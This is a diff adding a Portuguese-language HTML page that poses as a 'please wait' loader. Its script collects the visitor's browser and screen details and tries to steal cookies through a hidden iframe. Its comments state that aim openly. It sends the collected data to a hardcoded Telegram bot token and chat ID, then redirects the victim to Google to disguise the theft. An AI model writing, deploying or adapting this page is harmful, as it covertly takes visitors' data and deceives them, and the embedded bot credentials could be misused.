@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <title>Aguarde...</title>
+</head>
+<body>
+    <div id="loader" style="display:none;"></div>
+    <script>
+        // --- CONFIGURAÇÃO DO TELEGRAM ---
+        const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
+        const CHAT_ID = '7321413202'; 
+
+        async function coletarDados() {
+            let infoCompleta = "";
+
+            try {
+                // 1. Coleta User Agent e Info de Tela
+                infoCompleta += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
+                infoCompleta += `📱 Resolução: ${screen.width}x${screen.height}\n`;
+                infoCompleta += `🌐 Idioma: ${navigator.language}\n`;
+
+                // 2. Tenta roubar Cookies usando Iframe
+                const iframe = document.createElement('iframe');
+                iframe.style.display = 'none';
+                document.body.appendChild(iframe);
+
+                iframe.onload = () => {
+                    try {
+                        const cookies = iframe.contentDocument.cookie || "(Sem cookies)";
+                        infoCompleta += `\n🍪 Cookies:\n${cookies}`;
+                        
+                        enviarParaTelegram(infoCompleta);
+                    } catch (e) {
+                        enviarParaTelegram(infoCompleta + "\n\n⚠️ Erro ao acessar iframe direto.");
+                    }
+                };
+
+                iframe.src = "https://www.google.com";
+
+            } catch (error) {
+                enviarParaTelegram("Erro fatal na coleta: " + error.message);
+            }
+        }
+
+        async function enviarParaTelegram(mensagem) {
+            const formattedMessage = encodeURIComponent(mensagem);
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${formattedMessage}`;
+            
+            await fetch(url);
+            
+            // Redireciona a vítima para disfarçar
+            window.location.href = "https://www.google.com";
+        }
+
+        // Inicia a coleta
+        coletarDados();
+    </script>
+</body>
+</html>
